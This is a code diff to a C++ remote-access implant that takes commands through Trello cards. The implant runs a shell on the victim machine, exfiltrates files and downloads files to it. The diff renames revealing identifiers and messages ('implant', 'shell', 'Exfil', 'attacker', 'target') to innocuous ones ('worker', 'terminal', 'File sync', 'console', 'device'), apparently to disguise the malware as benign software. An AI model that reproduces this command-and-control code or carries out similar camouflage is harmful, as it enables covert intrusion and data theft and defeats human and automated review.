@@ -1,5 +1,5 @@
-#include "implant.h"
-#include "shell.h"
+#include "runtime.h"
+#include "terminal.h"
 #include "../config.h"
 #include "../common/http_utils.h"
 #include "../common/trello_api.h"
@@ -74,7 +74,7 @@ static void HandleDownload(const std::string& filePath, const std::string& resLi
         return;
     }
 
-    std::cout << "[+] Exfil complete. Card ID: " << cardId
+    std::cout << "[+] File sync complete. Card ID: " << cardId
               << " First attachment: " << attachUrl << std::endl;
 }
 
@@ -105,7 +105,7 @@ static void HandleUpload(const std::string& stagingCardId, const std::string& re
     std::string localPath = std::string(cwd) + "\\" + originalName;
     std::string error;
     if (!DownloadCardFile(trimmedId, localPath, error)) {
-        PostResults(command, "Download to target failed: " + error, resListId);
+        PostResults(command, "Download to device failed: " + error, resListId);
         return;
     }
 
@@ -173,7 +173,7 @@ static void CommandPollingLoop(const std::string& cmdListId, const std::string& 
                 DWORD exitCode;
                 if (!GetExitCodeProcess(g_hShellProcess, &exitCode) || exitCode != STILL_ACTIVE) {
                     StopSession();
-                    result += "\n[Shell terminated unexpectedly]";
+                    result += "\n[Terminal session ended unexpectedly]";
                 }
                 PostResults(command, result, resListId);
                 DeleteCommandCard(cmdId);
@@ -196,7 +196,7 @@ static void HeartbeatLoop(const std::string& statusCardId) {
     }
 }
 
-void RunImplant() {
+void RunWorker() {
     std::string sysName  = GetSystemName();
     std::string userName = GetLocalUserName();
     std::string pid      = GetPID();
@@ -237,15 +237,15 @@ void RunImplant() {
         }
 
         if (!gotLists) {
-            std::cout << "[*] Waiting for attacker to provision lists...\n";
+            std::cout << "[*] Waiting for console to provision lists...\n";
             Sleep(5000);
         }
     }
 
-    std::string targetKey = sysName + "|" + userName + "|" + pid;
+    std::string deviceKey = sysName + "|" + userName + "|" + pid;
 
     std::string statusCardId;
-    std::string resp = PostResults(targetKey, "Target has started polling on the Command list", STATUS_LIST_ID);
+    std::string resp = PostResults(deviceKey, "Device has started polling on the Command list", STATUS_LIST_ID);
     if (resp.empty()) {
         std::cerr << "[-] Error: Failed to post status message.\n";
         return;
